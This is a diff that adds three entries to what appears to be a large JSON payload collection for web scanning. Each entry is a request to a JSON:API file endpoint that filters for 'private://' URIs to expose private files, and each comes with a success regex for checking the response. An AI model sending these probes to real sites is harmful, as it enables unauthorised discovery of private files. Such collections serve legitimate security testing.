@@ -23538,5 +23538,38 @@
       "expected_status_code": 200,
       "success_regex": "Index of|exception|debug|server"
     }
+  },
+  {
+    "payload_id": "OWP-474795",
+    "vulnerability_category": "Security Misconfiguration",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/jsonapi/file/file?filter[uri.value][operator]=STARTS_WITH&filter[uri.value][value]=private%3A%2F%2F&page[limit]=0",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "Index of|exception|debug|server"
+    }
+  },
+  {
+    "payload_id": "OWP-474796",
+    "vulnerability_category": "Security Misconfiguration",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/fr/jsonapi/file/file?filter[uri.value][operator]=STARTS_WITH&filter[uri.value][value]=private%3A%2F%2F&page[limit]=0",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "Index of|exception|debug|server"
+    }
+  },
+  {
+    "payload_id": "OWP-474797",
+    "vulnerability_category": "Security Misconfiguration",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/en/jsonapi/file/file?filter[uri.value][operator]=STARTS_WITH&filter[uri.value][value]=private%3A%2F%2F&page[limit]=0",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "Index of|exception|debug|server"
+    }
   }
 ]
